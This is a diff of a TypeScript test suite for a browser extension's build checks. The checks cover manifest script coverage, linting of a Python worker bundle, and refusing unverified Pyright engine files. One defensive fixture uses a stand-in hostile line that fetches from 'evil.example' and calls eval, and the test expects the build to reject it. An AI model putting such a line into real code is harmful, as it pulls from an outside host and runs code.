@@ -2,13 +2,14 @@ import fs from "node:fs";
 import ts from "typescript";
 import { describe, expect, it } from "vitest";
 import { PY_WORKER_PROFILE, scanOffscreenBundle, TYPESCRIPT_PIN } from "../../scripts/offscreenAstLint.ts";
+import { pyBuildProblems } from "../../scripts/pyBuildChecks.ts";
 import { PY_ENGINE_FILES, PY_ENGINE_URLS, PY_WORKER_FILE } from "../indexer/py/pyWorkerFiles.ts";
 import { uncoveredScriptFiles } from "./manifest-lint.ts";
 import { pyEngineState } from "./py-engine-state.ts";
 
 const read = (rel: string): string => fs.readFileSync(new URL(`../../${rel}`, import.meta.url), "utf8");
 
-describe("coverage: pyWorker.js and the two engine files, nothing else", () => {
+describe("coverage: pyWorker.js only; the engine files stay uncovered until their content is verified", () => {
   const manifest = {
     background: { service_worker: "background.js" },
     content_scripts: [{ matches: ["https://github.com/*"], js: ["content-scripts/content.js"] }],
@@ -28,9 +29,11 @@ describe("coverage: pyWorker.js and the two engine files, nothing else", () => {
     expect(PY_ENGINE_FILES).toEqual(["pyright/codebaxEngine.js", "pyright/typeshed-stdlib.js"]);
     expect(PY_ENGINE_URLS.map((u) => u.slice(1))).toEqual([...PY_ENGINE_FILES]);
   });
-  it("covers pyWorker.js, and the engine files when present", () => {
+  it("covers pyWorker.js", () => {
     expect(covered([...base, PY_WORKER_FILE])).toEqual([]);
-    expect(covered([...base, PY_WORKER_FILE, ...PY_ENGINE_FILES])).toEqual([]);
+  });
+  it.each(PY_ENGINE_FILES)("does not cover %s by name (arbitrary JS at that path must fail)", (file) => {
+    expect(covered([...base, PY_WORKER_FILE, file]).join("\n")).toContain(file);
   });
   it.each([
     ["an undeclared extra script", "extra-worker.js"],
@@ -44,7 +47,7 @@ describe("coverage: pyWorker.js and the two engine files, nothing else", () => {
     ["a wasm file", "pyright/engine.wasm"],
     ["the engine file at another path", "codebaxEngine.js"],
   ])("fails %s", (_name, file) => {
-    expect(covered([...base, PY_WORKER_FILE, ...PY_ENGINE_FILES, file]).join("\n")).toContain(file);
+    expect(covered([...base, PY_WORKER_FILE, file]).join("\n")).toContain(file);
   });
 });
 
@@ -60,10 +63,10 @@ describe("py engine state: INCLUDED / NOT_INCLUDED / FAIL, never PASS", () => {
       expect(r.lines.join("\n")).not.toContain("PASS)");
     }
   });
-  it("reports both files with the worker as INCLUDED, with content NOT_VERIFIED", () => {
+  it("refuses INCLUDED with an error while content verification is not implemented", () => {
     const r = pyEngineState([...files, ...PY_ENGINE_FILES]);
     expect(r.state).toBe("INCLUDED");
-    expect(r.errors).toEqual([]);
+    expect(r.errors.join("\n")).toContain("refusing INCLUDED");
     expect(r.lines.join("\n")).toContain("NOT_VERIFIED");
   });
   it.each([
@@ -111,11 +114,48 @@ describe("the entrypoint source and the check-built wiring", () => {
     expect(config).not.toContain("content_security_policy");
     expect(config).toContain('resources: ["lazy.js"]');
   });
-  it("check-built.ts lints pyWorker.js with its own profile, keeps the offscreen lint and reports the engine state", () => {
-    const text = read("scripts/check-built.ts");
-    expect(text).toContain("builtPyWorkerLint(");
-    expect(text).toContain("pyEngineState(allFiles)");
-    expect(text).toContain("builtOffscreenLint(installedTypescript");
-    expect(text).toContain("PY_WORKER_FILE");
+  it("check-built.ts delegates the Python checks to pyBuildProblems", () => {
+    expect(read("scripts/check-built.ts")).toContain("...pyBuildProblems(");
+  });
+});
+
+describe("check-built level Python problems on fixture builds (behavioural)", () => {
+  const GOOD =
+    '(function(){"use strict";importScripts("/pyright/codebaxEngine.js","/pyright/typeshed-stdlib.js");})();';
+  const problems = (files: Record<string, string>): string[] => {
+    const lines: string[] = [];
+    const errors = pyBuildProblems(
+      Object.keys(files),
+      (rel) => files[rel] ?? "",
+      (l) => lines.push(l),
+    );
+    expect(lines.length).toBeGreaterThan(0);
+    return errors;
+  };
+  it("passes an engine-less build with a clean pyWorker.js", () => {
+    expect(problems({ "manifest.json": "{}", [PY_WORKER_FILE]: GOOD })).toEqual([]);
+  });
+  it("passes a build without pyWorker.js, reporting NOT_INCLUDED", () => {
+    expect(problems({ "manifest.json": "{}" })).toEqual([]);
+  });
+  it("fails a pyWorker.js that breaks its profile (the lint step cannot be skipped)", () => {
+    expect(problems({ [PY_WORKER_FILE]: `${GOOD}fetch("/x");` }).join("\n")).toContain("pyWorker.js: pyWorker bundle");
+    expect(problems({ [PY_WORKER_FILE]: "(function(){})();" }).length).toBeGreaterThan(0);
+  });
+  it("fails a build with both engine files and pyWorker.js, whatever the engine files contain", () => {
+    for (const content of ["", "self.codebaxEngine={};", 'fetch("https://evil.example/x");eval(1);'])
+      expect(
+        problems({
+          [PY_WORKER_FILE]: GOOD,
+          "pyright/codebaxEngine.js": content,
+          "pyright/typeshed-stdlib.js": content,
+        }).join("\n"),
+      ).toContain("refusing INCLUDED");
+  });
+  it("fails the same build at the coverage gate too", () => {
+    const manifest = { background: { service_worker: "background.js" } };
+    expect(uncoveredScriptFiles(manifest, [], ["background.js", PY_WORKER_FILE, ...PY_ENGINE_FILES]).length).toBe(
+      PY_ENGINE_FILES.length,
+    );
   });
 });
